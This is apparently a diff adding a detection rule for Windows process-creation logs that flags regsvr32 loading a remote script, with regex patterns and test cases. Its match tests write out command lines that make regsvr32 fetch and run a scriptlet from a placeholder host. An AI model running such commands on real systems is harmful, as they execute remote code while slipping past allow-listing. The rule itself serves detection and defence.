@@ -1,0 +1,21 @@
+id: regsvr32-remote
+title: Regsvr32 loads a remote script
+level: high
+tags: [attack.stealth, attack.t1218.010]
+logsource: {category: process_creation, product: windows}
+detection:
+  tool:
+    - Image|endswith: '\regsvr32.exe'
+    - OriginalFileName: 'REGSVR32.EXE'
+  remote:
+    CommandLine|re|i: '[-/–—―]i:["'']?(https?:|\\\\)'
+  # The same options and a .dll give away a renamed copy.
+  renamed:
+    CommandLine|re|i: '\s[-/–—―]i:["'']?https?://\S+\s.*\.dll\b'
+  condition: (tool and remote) or renamed
+tests:
+  match:
+    - {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s /n /u /i:http://203.0.113.5/a.sct scrobj.dll'}
+    - {Image: 'C:\ProgramData\j.exe', CommandLine: 'j.exe  /u /s /i:http://example.com/raw/x .\j.dll'}
+  ignore:
+    - {Image: 'C:\Windows\System32\regsvr32.exe', CommandLine: 'regsvr32 /s "C:\Program Files\App\shell.dll"'}
